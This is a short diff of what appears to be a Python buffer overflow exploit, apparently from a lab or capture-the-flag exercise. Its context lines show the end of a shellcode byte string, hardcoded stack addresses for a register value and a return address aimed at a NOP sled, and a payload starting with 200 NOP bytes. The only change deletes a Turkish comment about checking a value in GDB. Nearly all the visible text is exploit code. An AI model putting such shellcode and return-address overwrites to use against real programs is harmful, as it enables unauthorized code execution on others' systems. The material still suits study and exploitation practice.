@@ -14,7 +14,7 @@ shellcode = (
     b"\xcd\x80"
 )
 
-ecx_val  = 0xffffd010   # = ebp + 8 (GDB'de kontrol et)
+ecx_val  = 0xffffd010   # = ebp + 8 
 ret_addr = 0xffffce20   # NOP sled
 
 payload  = b"\x90" * 200
